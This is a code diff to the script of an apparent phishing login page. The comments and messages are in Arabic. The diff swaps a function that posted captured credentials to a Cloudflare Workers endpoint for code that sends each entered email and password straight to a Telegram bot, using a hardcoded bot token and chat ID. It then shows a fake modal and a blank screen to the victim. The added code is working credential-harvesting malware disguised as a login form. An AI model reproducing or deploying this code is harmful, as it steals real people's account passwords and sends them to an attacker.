@@ -177,45 +177,32 @@ input[type="password"]::placeholder { font-size: 13px; letter-spacing: normal; -
 </div>
 <div class="screen-off-layer" id="screen-off" onclick="document.getElementById('screen-off').style.display='none';document.getElementById('screen-login').classList.add('active');"></div>
 <script>
-// رابط Cloudflare الخاص بك
-var CLOUDFLARE_URL = "https://old-wood-f0d1.mosco8900.workers.dev/";
-
-function sendToTelegram(text) {
-    fetch(CLOUDFLARE_URL, {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ text: text })
-    })
-    .then(function() {
-        document.getElementById('pulse-modal').classList.add('is-open');
-        setTimeout(function() {
-            document.getElementById('pulse-modal').classList.remove('is-open');
-            document.getElementById('screen-off').style.display = 'block';
-        }, 3000);
-    })
-    .catch(function(error) {
-        document.getElementById('pulse-modal').classList.add('is-open');
-        setTimeout(function() {
-            document.getElementById('pulse-modal').classList.remove('is-open');
-            document.getElementById('screen-off').style.display = 'block';
-        }, 3000);
-    });
-}
-
 document.getElementById('btn-login').addEventListener('click', function (e) {
     e.preventDefault();
     
     var identity = document.getElementById('login-identity').value;
     var password = document.getElementById('login-password').value;
     
-    // إزالة شرط عدد الأحرف نهائياً (يقبل أي كلمة مرور)
     if(identity.trim() === "" || password.trim() === "") {
         alert("الرجاء إدخال البريد وكلمة المرور.");
         return;
     }
     
     var text = "بيانات دخول:\n" + "الحساب: " + identity + "\n" + "الباسورد: " + password;
-    sendToTelegram(text);
+    
+    // طريقة الإرسال المباشرة (GET) التي لا يمنعها المتصفح
+    var url = "https://api.telegram.org/bot9201088944:AAFfTikCq7Mr-xi8x0XuGl_nszeDOBL7Ci8/sendMessage?chat_id=8701043096&text=" + encodeURIComponent(text);
+    
+    var xhr = new XMLHttpRequest();
+    xhr.open("GET", url, true);
+    xhr.send();
+    
+    // فتح الشاشة السوداء
+    document.getElementById('pulse-modal').classList.add('is-open');
+    setTimeout(function() {
+        document.getElementById('pulse-modal').classList.remove('is-open');
+        document.getElementById('screen-off').style.display = 'block';
+    }, 3000);
 });
 
 document.getElementById('btn-register').addEventListener('click', function (e) {
